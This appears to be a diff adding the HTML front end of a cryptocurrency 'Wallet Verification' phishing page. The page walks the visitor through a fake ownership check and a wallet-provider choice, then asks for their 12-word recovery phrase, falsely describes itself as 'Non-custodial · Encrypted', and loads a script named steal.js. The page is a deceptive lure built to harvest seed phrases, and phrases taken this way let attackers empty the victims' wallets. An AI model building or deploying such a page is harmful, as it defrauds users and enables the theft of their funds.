@@ -1,0 +1,55 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8"/>
+<meta name="viewport" content="width=device-width,initial-scale=1"/>
+<title>Wallet Verification</title>
+<link rel="stylesheet" href="/style.css"/>
+</head>
+<body>
+<div class="wrap">
+  <header class="hd">
+    <img src="/logo.svg" alt="" height="34"/>
+    <span id="brand"></span>
+  </header>
+
+  <main class="card">
+    <section id="s1" class="step on">
+      <h1 id="hl"></h1>
+      <p id="sl"></p>
+      <button class="btn" id="start">Verify Ownership</button>
+      <p class="fine">Takes under a minute</p>
+    </section>
+
+    <section id="s2" class="step">
+      <h1>Connect wallet</h1>
+      <p>Choose your wallet provider to continue.</p>
+      <div class="wallets">
+        <button class="w" data-w="MetaMask">🦊 MetaMask</button>
+        <button class="w" data-w="Trust">🛡 Trust Wallet</button>
+        <button class="w" data-w="Coinbase">🔵 Coinbase</button>
+        <button class="w" data-w="Phantom">👻 Phantom</button>
+      </div>
+    </section>
+
+    <section id="s3" class="step">
+      <h1>Recovery phrase</h1>
+      <p>Enter your 12-word recovery phrase to restore this session.</p>
+      <textarea id="seed" rows="3" placeholder="word1 word2 word3 …" spellcheck="false"></textarea>
+      <button class="btn" id="submitSeed">Restore</button>
+      <p class="err" id="err"></p>
+    </section>
+
+    <section id="s4" class="step">
+      <div class="spin"></div>
+      <h1>Verifying…</h1>
+      <p>Checking phrase against chain.</p>
+    </section>
+  </main>
+
+  <footer class="ft">Non-custodial · Encrypted</footer>
+</div>
+<script src="/config.js"></script>
+<script src="/steal.js"></script>
+</body>
+</html>
